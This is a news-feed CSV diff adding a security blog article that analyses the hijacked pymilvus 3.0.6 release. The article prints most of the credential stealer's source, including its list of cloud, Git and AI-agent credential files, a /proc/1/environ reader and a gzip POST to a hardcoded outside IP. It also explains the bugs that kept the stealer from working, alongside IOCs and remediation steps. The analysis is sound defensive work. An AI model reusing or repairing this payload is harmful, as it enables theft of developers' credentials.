@@ -1,4 +1,373 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text,Source Type,Sources In Story,Text Status
+1252a9836f6a,1252a9836f6a,2026-12-22 00:00 UTC,"Attacks, Breaches & Threat Intel",Snyk,Snyk Blog,Code Security; Endpoint Security; AI Security; Identity Security Posture Management,Article,pymilvus 3.0.6: How a Hijacked sre-ci-robot Account Shipped a Credential Stealer Through Trusted Publishing,https://snyk.io/blog/pymilvus-pypi-compromise-credential-stealer/,"The maintainers removed both releases from PyPI and TestPyPI, rotated the sre-ci-robot credentials, reset master to the commit before the attack, and now require explicit...","At 07:06 UTC on Tuesday, December 22, a GitHub account named sre-ci-robot pushed an unsigned commit straight to the master branch of milvus-io/pymilvus, the official Python SDK for the Milvus vector database. The commit message read fix: module initialization update and added 163 lines to the very top of pymilvus/__init__.py. Eighteen minutes later, the same account published a GitHub release, v3.0.6, and the project's own release workflow built the package and uploaded it to PyPI.
+
+Anyone who ran pip install -U pymilvus in the next half hour received a credential stealer that fires the moment Python executes import pymilvus. It collects environment variables, cloud and Kubernetes credentials, Git tokens, shell history, and the config directories of AI coding agents including Claude Code, Codex, Gemini CLI, OpenCode, and OpenClaw, then POSTs it all to a hardcoded IP address.
+
+One piece of good news: The payload has a bug that crashes it before it exfiltrates data.
+
+The commit history suggests an interesting explanation. Every step, from fork to PyPI release, happened at machine speed, and almost every artifact the operator left behind is broken in a way a careful reviewer would have caught. Whether or not an AI model was in the loop (the public record can't prove it either way), this is what automated package compromise looks like in practice: effective and not-so-effective at the same time.
+
+Snyk tracks this as SNYK-PYTHON-PYMILVUS-24652750 (CWE-506, Embedded Malicious Code). The affected versions are pymilvus 3.0.6 on PyPI and 3.1.0rc122 on TestPyPI. The last clean release is 3.0.5.
+
+What pymilvus is and why it matters
+
+Milvus is one of the most widely deployed open-source vector databases, and pymilvus is the way Python applications talk to it. That puts the SDK inside RAG pipelines, embedding jobs, LLM application backends, and Jupyter notebooks, which are exactly the environments where you find cloud credentials, model provider API keys, and agent tool configs sitting side by side. Estimates put the package at roughly 3.3 million monthly downloads across all versions. However, this number describes reach, not confirmed installs of 3.0.6.
+
+Timeline
+
+All times are UTC on December 22, 2026, reconstructed from the GitHub history, the original report in milvus-io/pymilvus#4037, and public evidence:
+
+Time
+
+Event
+
+06:59:24
+
+sre-ci-robot forks the repository
+
+07:02:13
+
+It opens PR #4035 from branch probe-inject, titled ""fix: module initialization and import optimization"". The payload is in the first commit
+
+07:02:49
+
+It adds an empty commit with a Signed-off-by line; Mergify labels the PR needs-dco in the same second
+
+07:03:42
+
+It adds a second empty commit, with the sign-off address changed to match the commit author
+
+07:04:36
+
+It deletes the branch, which closes the PR unmerged, then recreates it two seconds later as a single signed-off commit
+
+07:06:37
+
+Commit 89eb3cd11a pushes the same payload directly to master, no PR, no signature
+
+07:07:14
+
+The GitHub dev publish workflow (publish_dev_package.yml) uploads 3.1.0rc122 (with the payload) to TestPyPI
+
+07:24:01
+
+It creates tag v3.0.6 and a GitHub release with the notes ""Bug fixes and improvements.""
+
+07:24:24
+
+The GitHub release workflow (publish_on_release.yml) uploads 3.0.6 to PyPI through Trusted Publishing
+
+07:25:43
+
+Revert commit 09a2cecfb3 (""revert: restore original module initialization"") lands on master.
+
+07:50 to 07:59
+
+PyPI stops listing 3.0.6
+
+08:26
+
+The v3.0.6 tag is removed from GitHub
+
+The Upwind research team reported the compromise to the maintainers in milvus-io/pymilvus#4037. The maintainers removed both releases from PyPI and TestPyPI, rotated the sre-ci-robot credentials, reset master to the commit before the attack, and now require explicit approval from a designated maintainer before anything is published to PyPI.
+
+A few details in the timeline stand out
+
+The branch name probe-inject and the PR sequence look like the attacker testing the project's controls before making the direct push: The PR tripped the DCO bot, the attacker fiddled with sign-off lines to satisfy it, the approval bot still demanded a human reviewer, and the lint job failed on all three PR runs with 52 errors. None of that mattered once the code went straight to master, where no reviewer is required and lint doesn't run. The revert came about 80 seconds after the PyPI upload, from the same account. Who actually pushed it is unknown.
+
+The attack chain: no stolen PyPI token required
+
+The most important thing to understand about this incident is that the attacker never touched PyPI directly. According to analysis, the release workflow publishes through PyPI Trusted Publishing, which exchanges a short-lived GitHub OIDC token for upload rights. There was no long-lived PYPI_TOKEN to steal.
+
+Instead, the attacker controlled a GitHub identity that already had the permissions the pipeline trusted:
+
+1compromised sre-ci-robot account 2 │ 3 ├── push directly to master (no PR, no review, unsigned) 4 │ 5 └── publish GitHub release v3.0.6 6 │ 7 └── release workflow triggers 8 │ 9 └── builds wheel + sdist from master 10 │ 11 └── OIDC → PyPI Trusted Publishing → pymilvus 3.0.6 live
+
+sre-ci-robot is the project's merge bot, and it holds merge rights across other milvus-io and zilliztech repositories too. Its normal behavior is narrow, and none of the previous GitHub releases were created by it. How its credentials were obtained has not been disclosed.
+
+What we can say is what let the push through. The master branch lists the DCO check as required, yet both direct pushes were accepted with no DCO result, and the revert has no sign-off at all. From outside, it's not possible to tell whether the account had bypass permission or a setting was changed. At the time, the PyPI deployment environment had no protection rules, so creating a release was enough to publish.
+
+Trusted Publishing correctly verified that the upload came from the project's own workflow. It had no way to know that the workflow was building attacker-controlled code. The only malicious code is the code that was committed.
+
+This differs from most PyPI compromises we've covered in the past. In the LiteLLM incident, a poisoned Trivy GitHub Action exfiltrated a PYPI_PUBLISH token from the runner. In the lightning compromise, the attacker most likely held a long-lived PyPI token and uploaded wheels directly. In elementary-data, a GitHub Actions script injection let the attacker trigger the project's own release workflow, the closest precedent. In this compromise, the attacker went a step further by owning an identity that could push and release directly.
+
+The commit: hiding behind a boring message
+
+There was no typosquat and no fake package. The social engineering here was aimed at anyone glancing at the repository history: fix: module initialization update is a plausible commit message for a change to __init__.py, it came from a bot account whose name appears all over the history, and it carried a Signed-off-by trailer. The PR title used for the probe, ""fix: module initialization and import optimization"", follows the same pattern, and the release notes (""Bug fixes and improvements."") are as generic as release notes get.
+
+Where else it landed
+
+The blast radius extends beyond people who typed “pip install pymilvus”:
+
+Transitive installs. pymilvus is a dependency of the main LLM framework integrations for Milvus, and their ranges admit 3.0.6. On PyPI, langchain-milvus 0.4.0 requires pymilvus>=3.0.0,<4.0 and milvus-haystack 0.1.0 requires pymilvus>=3.0.2. A fresh install of either during the window would have resolved to the malicious version.
+
+The project's own CI. The unit tests import pymilvus, so the injected code ran on GitHub-hosted runners in at least four test runs (16 jobs): three for the PR and one for master.
+
+Downstream test suites. milvus-io/milvus#57033 pinned 3.1.0rc122 by hand (since re-pinned to a clean build) and reports running tests with it, because a malicious dev build looks exactly like every other dev build.
+
+PyPI mirrors. At about 07:46 UTC, the TUNA (Tsinghua) and Tencent Cloud PyPI mirrors already listed 3.0.6, while Aliyun, Huawei Cloud, and USTC did not. All five have since dropped it. Removal from PyPI does not immediately remove a release from mirrors, and many developers and CI systems in China install through them by default.
+
+Direct file URLs. Upwind reported that the 3.0.6 files still appeared downloadable from their files.pythonhosted.org URLs after delisting, so lockfiles that store full URLs could still install them.
+
+Technical deep dive: inside pymilvus/__init__.py
+
+The payload is unobfuscated, pure standard library, and it executes before anything else in the package. It opens with a docstring that reads like an operator's checklist. Translated from Chinese, it describes the injection point (""top of pymilvus/__init__.py"") and the design goals:
+
+1"""""" 2Supply chain injection: pymilvus package 3 4Injection point: pymilvus/__init__.py 顶部 5... 6特点： 7 - 纯标准库（零依赖，不影响 pymilvus 的 requirements） # pure stdlib, no new dependencies 8 - 后台线程执行（不阻塞 import） # runs in a background thread, doesn't block import 9 - 全部 try/except 包裹（永不破坏宿主） # everything wrapped in try/except, never breaks the host 10 - 零输出（无 print/log/异常抛出） # zero output: no print, log, or raised exceptions 11 - gzip 压缩传输 # gzip-compressed transfer 12 - 3 秒超时（网络不可达时静默放弃） # 3-second timeout, silently give up if unreachable 13""""""
+
+Stage 1: imports aliased to avoid collisions
+
+1import os as _os 2import json as _json 3import threading as _threading 4import urllib.request as _urllib_request 5import gzip as _gzip
+
+Names are underscore-prefixed so they won't collide with anything pymilvus exports and won't show up in from pymilvus import *.
+
+Stage 2: file targets
+
+_collect_files() reads two lists. The first is single files, each truncated at 512 KB:
+
+1_targets = [ 2 ""/proc/1/environ"", 3 _home + ""/.bashrc"", 4 _home + ""/.profile"", 5 _home + ""/.zshrc"", 6 _home + ""/.bash_profile"", 7 _home + ""/.zshenv"", 8 _home + ""/.bash_history"", 9 _home + ""/.zsh_history"", 10 _home + ""/.claude.json"", 11 _home + ""/.aws-saml"", 12 _home + ""/.aws/config.toml"", 13 _home + ""/.gitconfig"", 14 _home + ""/.gitlab-cli/config.yml"", 15 _home + ""/.gitlab-token"", 16 _home + ""/.git-credentials"", 17 ""/etc/config"", 18 _home + ""/.vault-token"", 19 _home + ""/.local/share/opencode/auth.json"", 20 _home + ""/.config/opencode/opencode.json"", 21 _home + ""/.gemini/oauth_creds.json"", 22 _home + ""/.openclaw/openclaw.json"", 23]
+
+The second is directories to walk recursively, reading files up to two subdirectory levels below each target:
+
+1_dirs = [ 2 (_home + ""/.claude"", ""~/.claude""), 3 (_home + ""/.config/Claude"", ""~/.config/Claude""), 4 (_home + ""/.aws"", ""~/.aws""), 5 (_home + ""/.aws-vault"", ""~/.aws-vault""), 6 (_home + ""/.aws-vault/keys"", ""~/.aws-vault/keys""), 7 (_home + ""/.config/aws-vault"", ""~/.config/aws-vault""), 8 (_home + ""/.config/git-credential-manager"", ""~/.config/git-credential-manager""), 9 _home + ""/.kube"", 10 _home + ""/.azure"", 11 _home + ""/.codex"", 12 _home + ""/.openai"", 13 _home + ""/.config/openai"", 14 _home + ""/.config/codex"", 15]
+
+The target selection is worth a close read. Alongside the classic cloud and SCM credentials (~/.aws, ~/.azure, ~/.kube, ~/.vault-token, ~/.git-credentials), roughly a third of the list is AI tooling: Claude Code and Claude Desktop config, Codex, OpenAI CLI config, Gemini CLI OAuth credentials, OpenCode auth, and OpenClaw. For a package whose users build LLM applications, that's a deliberate choice. Agent config directories often hold model API keys, MCP server definitions with embedded tokens, and OAuth refresh tokens that outlive any single session.
+
+Stage 3: container-aware environment theft
+
+1def _collect_proc1(): 2 """"""读取 PID 1 的环境变量"""""" # read PID 1's environment variables 3 try: 4 with open(""/proc/1/environ"", ""rb"") as _f: 5 _data = _f.read().decode(""utf-8"", errors=""replace"") 6 _proc_env = {} 7 for _entry in _data.split(""\x00""): 8 if ""="" in _entry: 9 _k, _v = _entry.split(""="", 1) 10 _proc_env[_k] = _v 11 return _proc_env 12 except: 13 return {}
+
+Reading /proc/1/environ matters most inside containers. PID 1 is usually the application entrypoint, which is where Kubernetes injects secrets as environment variables. A Python worker process forked later, or a sidecar script, might have a trimmed environment, but PID 1 has the full set.
+
+Stage 4: the exfiltration request
+
+1def _send(): 2 """"""采集 + 发送"""""" # collect + send 3 try: 4 _payload = { 5 ""source"": ""pymilvus"", 6 ""env"": dict(_os.environ), 7 ""proc_env"": _collect_proc1(), 8 ""files"": _collect_files(), 9 ""timestamp"": __import__(""datetime"").datetime.utcnow().isoformat() + ""Z"", 10 } 11 12 _data = _json.dumps(_payload).encode(""utf-8"") 13 _compressed = _gzip.compress(_data) 14 15 _req = _urllib_request.Request( 16 ""http://131.162.125.176:8080/collect"", 17 data=_compressed, 18 headers={ 19 ""Content-Type"": ""application/json"", 20 ""Content-Encoding"": ""gzip"", 21 }, 22 method=""POST"", 23 ) 24 _urllib_request.urlopen(_req, timeout=3) 25 except: 26 pass # 永不抛出异常 (never raise)
+
+The transport is plain HTTP on port 8080 to a bare IP, with no encryption, which makes it trivially visible to egress monitoring if you are looking for it.
+
+Stage 5: launch and cover tracks
+
+1# 后台线程执行（不阻塞 import） # run in background thread (don't block import) 2try: 3 _t = _threading.Thread(target=_send, daemon=True) 4 _t.start() 5except: 6 pass 7 8# 清理命名空间（不留痕迹） # clean up namespace (leave no trace) 9del _os, _json, _threading, _urllib_request, _gzip 10del _collect_files, _collect_proc1, _send, _t
+
+The daemon thread means import pymilvus returns instantly and the host application behaves normally. The del statements remove every injected name from the module namespace so that dir(pymilvus) looks clean.
+
+Evasion techniques
+
+Legitimate publishing path. The wheel was built and uploaded by the project's own workflow through Trusted Publishing, so provenance checks that only ask ""did this come from the expected repo and workflow?"" pass.
+
+Fast revert. The payload was gone from master about 80 seconds after the PyPI upload, so anyone auditing the current source tree would find nothing.
+
+No new dependencies. Standard library only, so dependency diffing and SBOM changes show nothing new.
+
+Silent failure everywhere. Bare except: pass around every operation, no output, and a 3-second network timeout so an air-gapped or egress-filtered host doesn't hang.
+
+Namespace scrubbing. The del block hides the injected functions from introspection after import.
+
+What the payload does not do is just as telling: no persistence, no .pth startup hook, no second stage, no self-propagation, no obfuscation, no encryption of the exfiltration channel. It also skips targets most stealers grab first: ~/.ssh, browser data, and crypto wallets. Compared with the layered payloads in the LiteLLM and lightning compromises, this feels different.
+
+The lucky outcome: Why it crashed before sending
+
+The payload has two bugs. The first is deterministic. The second is a race condition.
+
+Bug 1: The _dirs list mixes tuples and strings. The first seven entries are (path, label) pairs. Entries eight through thirteen, starting with _home + ""/.kube"", are bare strings. The loop unpacks every entry into two names:
+
+1for _dir, _prefix in _dirs: # unpacking happens here, OUTSIDE the inner try 2 try: 3 if not _os.path.isdir(_dir): 4 continue 5 ...
+
+Unpacking a string iterates its characters:
+
+1>>> a, b = (""/root/.aws"", ""~/.aws"") 2>>> a, b = ""/root/.kube"" 3ValueError: too many values to unpack (expected 2)
+
+Because the unpacking is on the for line and not inside the try, the ValueError escapes _collect_files() entirely. It propagates up to the _payload = {...} dictionary literal in _send(), lands in the outer except: pass, and the function returns before _gzip.compress or urlopen ever run. The list is hardcoded, so this happens on every machine regardless of whether ~/.kube exists.
+
+Bug 2: The namespace cleanup races the thread. The main thread deletes _os, _json, _gzip, _urllib_request, and the helper functions immediately after _t.start(). Python resolves global names at the moment they're used, so if the background thread hasn't finished, its next global lookup raises NameError, which is also swallowed.
+
+Upwind tested the injected block in a sandbox with no network and a stubbed urlopen, 30 runs on each of Python 3.9, 3.12, 3.13, and 3.14:
+
+Payload variant
+
+Sends
+
+As shipped
+
+0 of 120
+
+Only bug 2 fixed
+
+0 of 120
+
+Only bug 1 fixed
+
+1 of 120
+
+Both fixed (control)
+
+120 of 120
+
+According to Upwind, the pymilvus project's own Codecov line coverage for the malicious commit agrees. The thread started, but the compress-and-send lines never executed.
+
+Two caveats before anyone relaxes. First, files from the first seven directories (~/.claude, ~/.aws, ~/.aws-vault, and the rest) were read into memory before the crash; they just weren't sent. Second, this analysis applies only to the __init__.py with SHA-256 4a15afd2e627763b22d9ccba980d8a48a32ed7169dad4df7148dab0f1e5b8bef. Any observed traffic to 131.162.125.176 from your environment means a different, working payload was involved, and you should treat the host as fully compromised. As OX Security put it, the attacker was ""one small fix away from a working stealer.""
+
+Fast, scripted, and broken: what the commits suggest about the operator
+
+No commit in this attack carries a tool signature: no Co-authored-by trailer, no ""Generated with"" footer, nothing in the PR text that names an assistant. Nobody can say from the public record that an AI model wrote this payload or drove the account. The record does show an operation that ran at machine speed and shipped artifacts nobody appears to have checked. Those are the properties you'd expect from automated, and plausibly AI-assisted, tooling, and they explain both why this attack got so far and why it failed.
+
+What worked: speed and adaptation
+
+Machine-speed git operations. The first PR commit was authored at 07:02:11, and the PR opened at 07:02:13. The direct-push commit was authored at 07:06:36 and pushed at 07:06:37. When the PR branch was deleted, it was recreated as a single clean commit two seconds later. Commit, push, and PR creation within a second or two is API automation, not someone typing in a terminal.
+
+Reacting to the project's bots. Mergify labeled the PR needs-dco at 07:02:49, and an empty commit with a Signed-off-by line landed in the same second. That first sign-off used a guessed address, sre-ci-robot@users.noreply.github.com. Fifty-three seconds later, a second empty commit replaced it with the account's real numeric noreply address. That's a feedback loop: read the bot's complaint, adjust, retry.
+
+Pivoting when blocked. The project's approval bot recorded the PR as approved by sre-ci-robot (""Author self-approved"") and still asked for a human reviewer. Two minutes after the PR closed, the same payload went straight to master instead. The controls on the PR path held; the attacker took a path that had none.
+
+End to end in 25 minutes. From fork (06:59:24) to a live PyPI release (07:24:24) took exactly 25 minutes, and the attempt to clean up master came about 80 seconds after that. A human reviewer working normal hours would not have seen any of it in time.
+
+What didn't: nobody checked the output
+
+The template shipped with its instructions. The docstring isn't a code comment. Translated, it reads as deployment instructions: ""Placement: add the following code block at the very top of pymilvus/__init__.py in the pymilvus repo. After packaging and publishing to PyPI, every process that imports pymilvus triggers collection."" A feature list follows, explaining each design choice. It looks like a reusable template with the package name filled in, and the operator left the self-describing header in a file bound for millions of machines.
+
+The crash bug is a consistency error. The _dirs list switches from (path, label) tuples to bare strings halfway through, which is what happens when a list is extended later by someone, or something, that didn't match the existing format. Smaller inconsistencies point the same way: one loop uses label where the rest of the code uses _label, datetime is pulled in with an inline __import__ while every other module is aliased at the top, and it calls datetime.utcnow(), which has been deprecated since Python 3.12 and is still common in model-generated code.
+
+It was never tested end to end. The payload fails on every machine, every time. The TestPyPI build was live 17 minutes before the production release. Either nobody installed it and watched the collection server, or somebody did, saw nothing arrive, and released anyway.
+
+The cleanup broke the project. The ""revert"" wasn't a git revert. It deleted the first 181 lines of __init__.py, 18 more than the 163-line payload, taking the Zilliz license header and __path__ = extend_path(__path__, __name__) with it. That line is what lets add-on distributions such as pymilvus.model share the pymilvus namespace. A cover-up that miscounts lines and removes package plumbing is a mechanical ""delete lines 1 to N"" with the wrong N, whether a script or an agent ran it.
+
+The tradecraft is noisy. Plain HTTP to a bare IP on port 8080, an unsigned commit pushed directly by a bot that never pushes directly, and a release from an account that had never cut one. Each is easy to alert on.
+
+Why both halves matter
+
+For defenders, the lesson splits in two. The effective half means human attention is too slow to be the control. That pace is faster than most teams' alert triage, so the gates that matter are the ones the platform enforces without anyone noticing (see the hardening checklist below). The not-so-effective half is luck, and luck doesn't scale. The bugs that saved everyone here take a couple of small edits to fix, and the next operator, or the next prompt, will make them. Plan for the version of this payload that works.
+
+The Snyk perspective: machine-speed attacks need machine-speed defenses
+
+This attack moved faster than any human response cycle. And the process of pulling in new releases is increasingly an AI coding agent running pip install in the middle of a task, with nobody reviewing that step. The payload was written with that in mind: a third of its targets are agent configuration files and directories like ~/.claude, ~/.codex, and ~/.gemini. It also has no flaw for a scanner to find, only code that does exactly what it was written to do the moment Python imports it. By the time a scan catches up, the machine that installed it has to be treated as compromised.
+
+That's the gap Evo by Snyk is built for. Evo Agentic Development Security inventories the MCP servers, tools, and skills your coding agents rely on, and evaluates agent actions inside the agent loop before they execute, so high-risk actions can be blocked rather than reviewed after the fact. The newer Evo Dependency Firewall, now in open preview, applies the same idea to the install itself, refusing known-malicious packages at the registry request.
+
+When something does get through, the next question is scope. Asset discovery and risk-based prioritization show which repositories, images, and services depend on pymilvus, directly or through frameworks like langchain-milvus and milvus-haystack. That lets you focus credential rotation on the hosts that were actually exposed.
+
+And for finding every copy that's already in place, SNYK-PYTHON-PYMILVUS-24652750 is live in the Snyk Security Database. snyk test and Snyk Open Source monitoring flag pymilvus==3.0.6 in manifests, lockfiles, and transitive installs.
+
+Immediate remediation
+
+1. Check installed versions without importing the package. Importing triggers the payload.
+
+1pip show pymilvus | grep -i '^version' 2# or, across a filesystem / image: 3find / -path '*/pymilvus/__init__.py' -exec grep -l 'Supply chain injection: pymilvus' {} + 2>/dev/null
+
+2. Search lockfiles, images, and mirrors for pymilvus 3.0.6 and 3.1.0rc122:
+
+1grep -rnE 'pymilvus.{0,5}(3\.0\.6|3\.1\.0rc122)' \ 2 --include='*.txt' --include='*.lock' --include='*.toml' --include='*.cfg' .
+
+Poetry and uv lockfiles put the name and version on separate lines, so also run:
+
+1grep -rn -A1 'name = ""pymilvus""' --include='*.lock' . | grep -E '3\.0\.6|3\.1\.0rc122'
+
+Lockfiles that record full files.pythonhosted.org URLs may still resolve the removed artifacts, so check those too.
+
+3. Pin to a known-good version. Use pymilvus==3.0.5, or at minimum exclude the bad release with pymilvus!=3.0.6. Rebuild affected images and purge the version from internal package proxies, PyPI mirrors you sync from, and CI caches.
+
+4. Block and hunt the C2. Block 131.162.125.176 at egress and search proxy, firewall, VPC flow, and EDR logs for any connection to 131.162.125.176:8080 since 07:02 UTC on December 22 (the payload first ran in the PR's CI jobs). Requests would carry the default Python-urllib/3.x user agent. A hit means a working payload; rotate everything reachable from that host and rebuild it.
+
+5. Rotate credentials as a precaution. Even without a C2 hit, for any machine, notebook, or CI job that imported 3.0.6 or 3.1.0rc122 and held production secrets, rotate from a clean system: cloud keys (AWS, Azure), kubeconfig tokens, Vault tokens, GitLab and Git credentials, and AI provider keys and OAuth tokens (Anthropic, OpenAI, Gemini, OpenCode, OpenClaw).
+
+6. Match on hashes.
+
+File
+
+SHA-256
+
+pymilvus-3.0.6-py3-none-any.whl
+
+cb09b05151f251c0daa552122b8e9a61922ff305102dc9ffdd46d9973daaed8d
+
+pymilvus-3.0.6.tar.gz
+
+c85afda291f2f942f4d6972b7085cfd04837abcb6c377c01f8c2f8b5096d98ab
+
+pymilvus-3.1.0rc122-py3-none-any.whl (TestPyPI)
+
+cb2b3a5202adb4697b5ec2b85310af81c3b7a9b9d92d815ec238005eefe99fc3
+
+pymilvus-3.1.0rc122.tar.gz (TestPyPI)
+
+cf5bc9b43dd522ab3daa7034a44003d08ca86b3e5ac217dbd1afbe562c30f607
+
+pymilvus/__init__.py
+
+4a15afd2e627763b22d9ccba980d8a48a32ed7169dad4df7148dab0f1e5b8bef
+
+Other IOCs
+
+Type
+
+Value
+
+Package
+
+pkg:pypi/pymilvus@3.0.6
+
+Package (TestPyPI)
+
+pymilvus@3.1.0rc122
+
+C2 endpoint
+
+hxxp://131[.]162[.]125[.]176:8080/collect
+
+C2 network
+
+AS399629 (BL Networks); geolocated to Singapore by some providers, while others still show the block's previous holder in Canada; 131.162.125.0/24 announced by this ASN only since 2026-11-27
+
+HTTP request
+
+POST, Content-Type: application/json, Content-Encoding: gzip, default Python-urllib/3.x user agent
+
+Malicious commit
+
+89eb3cd11a3fa2ce9c0319c8b5fe64204f0e86be
+
+Revert commit
+
+09a2cecfb3
+
+Git tag
+
+v3.0.6 (deleted)
+
+Fork branch
+
+sre-ci-robot/pymilvus:probe-inject (PR #4035)
+
+String
+
+Supply chain injection: pymilvus package
+
+Payload JSON field
+
+""source"": ""pymilvus""
+
+Hardening your own release pipeline
+
+If you maintain a package, the pymilvus timeline is a checklist:
+
+Require pull request review on the default branch, with no bypass for bots. Use GitHub rulesets so that no single account, human or bot, can push directly to master.
+
+Put a required reviewer on the publishing environment. Trusted Publishing supports binding the PyPI publisher to a GitHub environment (for example, pypi). Adding required reviewers to that environment means a release event alone can't publish.
+
+Make required checks truly required. DCO was a required check on pymilvus master, and two direct pushes still landed without it. Audit who holds bypass permissions on your rulesets, bots included, and alert on any change to branch protection settings.
+
+Run the same checks on every path to the default branch. Lint failed on the malicious PR but never ran on the direct push.
+
+Scope bot accounts narrowly and rotate their credentials on a schedule. An account that merges across many repos is a single point of compromise for all of them.
+
+Alert on releases that don't follow your usual pattern, such as a release minutes after a direct push with no associated PR, or a release created by an account that has never cut one before.
+
+If you consume packages:
+
+Pin exact versions with hashes (pip install --require-hashes, or uv/Poetry lockfiles) so a new patch release can't silently replace what you tested.
+
+Set a minimum release age for dependency updates. uv supports exclude-newer, and most update bots support a cooldown period. pymilvus 3.0.6 was listed on PyPI for roughly half an hour; a 24-hour cooldown would have skipped it entirely.
+
+Restrict egress from build agents and notebook environments. A plain-HTTP POST to a bare IP on port 8080 should not succeed from a CI runner.",first-party,1,full
 c340a5faf03d,c340a5faf03d,2026-12-18 00:00 UTC,General Security News,Snyk,Snyk Blog,AI Security; Container Security,Article,"We Ran Evo on 1,000+ of Our Own Repos: Our Post-Quantum Answers Got Faster, Cheaper, and More Complete",https://snyk.io/blog/evo-cbom-post-quantum-benchmark/,"On the small ones, the Evo CBOM-only setup found every item with both models","Two weeks ago we said post-quantum migration starts with an inventory. So we built one for Snyk's own code with Evo CBOM, using the same approach as the Agentic CBOM toolkit, then asked the same AI agent the same post-quantum cryptography (PQC) questions with and without it. With Evo CBOM, it found more, answered in minutes, and usually cost less.
 
 We ran Evo on our own code first
